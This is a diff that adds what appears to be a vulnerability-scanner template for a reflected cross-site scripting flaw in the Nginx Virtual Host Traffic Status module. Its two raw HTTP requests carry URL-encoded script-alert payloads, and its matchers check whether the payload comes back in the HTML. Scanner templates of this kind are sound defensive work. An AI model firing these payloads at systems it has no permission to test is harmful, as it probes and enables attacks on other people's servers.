@@ -1,0 +1,36 @@
+id: nginx-module-vts-xss
+info:
+  name: Nginx Virtual Host Traffic Status Module - Cross-Site Scripting
+  severity: high
+  tags:
+  - nginx
+  - xss
+  - status
+  - vuln
+requests:
+- raw:
+  - 'GET /_404_%3E%3Cscript%3Ealert(1337)%3C%2Fscript%3E HTTP/1.1
+
+    Host: {{Hostname}}
+
+    '
+  - 'GET /status%3E%3Cscript%3Ealert(7331)%3C%2Fscript%3E HTTP/1.1
+
+    Host: {{Hostname}}
+
+    '
+  matchers-condition: and
+  matchers:
+  - type: dsl
+    dsl:
+    - status_code_2 == 200
+    - contains(header_2, 'text/html')
+    - contains(tolower(body_2), '<script>alert(7331)</script>')
+    condition: and
+  - type: dsl
+    dsl:
+    - '!contains(tolower(body_1), ''<script>alert(1337)</script>'')'
+    condition: and
+fingerprint:
+  technologies:
+  - nginx
